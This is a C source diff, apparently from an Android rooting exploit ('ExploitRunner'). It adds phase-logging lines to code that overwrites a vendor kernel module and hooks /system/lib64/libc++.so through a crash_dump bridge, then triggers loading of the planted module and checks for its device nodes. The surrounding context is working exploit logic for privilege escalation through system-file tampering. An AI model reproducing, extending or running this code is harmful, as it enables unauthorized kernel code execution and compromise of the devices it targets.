@@ -444,6 +444,7 @@ static int patch_checked(const char *path, const char *payload, size_t len,
 }
 
 static int patch_ko(struct Reporter *reporter) {
+    REPORTLN("@phase native_patch_crash_dump");
     if (strcmp(libcxx_ko_target, kHzH4KoTarget) != 0) {
         REPORTLN("unsupported HZH4 vendor target: %s", libcxx_ko_target);
         return 1;
@@ -477,6 +478,7 @@ static int patch_ko(struct Reporter *reporter) {
     /* Java stat may be hidden by SELinux. Prove through the crash_dump
      * bridge that the exact HZH4 target is readable and reaches its
      * inventory-backed final block before modifying the vendor file. */
+    REPORTLN("@phase native_df_self_probe");
     uint8_t target_probe[16];
     if (read_vendor_content(kHzH4KoTargetBytes - 16, target_probe, reporter) < 0) {
         REPORTLN("HZH4 vendor target is absent, unreadable, or smaller than %ldB",
@@ -489,6 +491,7 @@ static int patch_ko(struct Reporter *reporter) {
     size_t ko_len_padded;
     char *ko_buf = pad16(ko->start, (size_t)(ko->end - ko->start), &ko_len_padded);
     if (!ko_buf) return -1;
+    REPORTLN("@phase native_patch_vendor_df_self");
 
     /* patch #2: write KO into vendor lib via crash_dump bridge.
      * Loopback UDP can drop a packet after splice but before ESP decrypt
@@ -528,6 +531,7 @@ static int patch_ko(struct Reporter *reporter) {
         REPORTLN("patch #2 verification failed after %d rounds; refusing to load a partial KO", round);
         ret = -1;
     }
+    if (!ret) REPORTLN("@phase native_df_self_verified");
     free(ko_buf);
     return ret;
 }
@@ -700,11 +704,13 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 
     int rc = 3;
     if (patch_ko(reporter)) goto done;
+    REPORTLN("@phase native_patch_libcxx");
     if (patch_hook("/system/lib64/libc++.so",
                    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                    libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
                    reporter, &libcxx_r)) goto done;
 
+    REPORTLN("@phase native_stray_check");
     rc = 2;
     usleep(500000);
     /* o1s stray filter: round-0 mismatches mean splice blocks
@@ -719,6 +725,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         rc = 3;
         goto done;
     }
+    REPORTLN("@phase native_df_self_insmod");
     REPORTLN("* triggering...");
     createOrphanProcess(reporter);
 
@@ -767,8 +774,14 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
             }
             seen[j] = 1;
             REPORTLN("%s", markers[j].msg);
-            if (!strcmp(markers[j].path, "/dev/dfm0")) saw_dfm0 = 1;
-            if (!strcmp(markers[j].path, "/dev/dfr0")) saw_dfr0 = 1;
+            if (!strcmp(markers[j].path, "/dev/dfm0")) {
+                saw_dfm0 = 1;
+                REPORTLN("@phase native_daemon_ready");
+            }
+            if (!strcmp(markers[j].path, "/dev/dfr0")) {
+                saw_dfr0 = 1;
+                REPORTLN("@phase native_df_self_loaded");
+            }
             if (!strcmp(markers[j].path, "/dev/dfWB")) saw_dfwb = 1;
             if (saw_dfm0 && saw_dfr0) {
                 rc = 0;
@@ -796,6 +809,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     }
     REPORTLN("***FAILED***: check logs");
 done:
+    REPORTLN("@phase native_cleanup");
     if (rc == 3) REPORTLN("***FAILED***: failed to patch files");
     REPORTLN("=== cleanup ===");
     restore_hook(&libcxx_r, reporter);
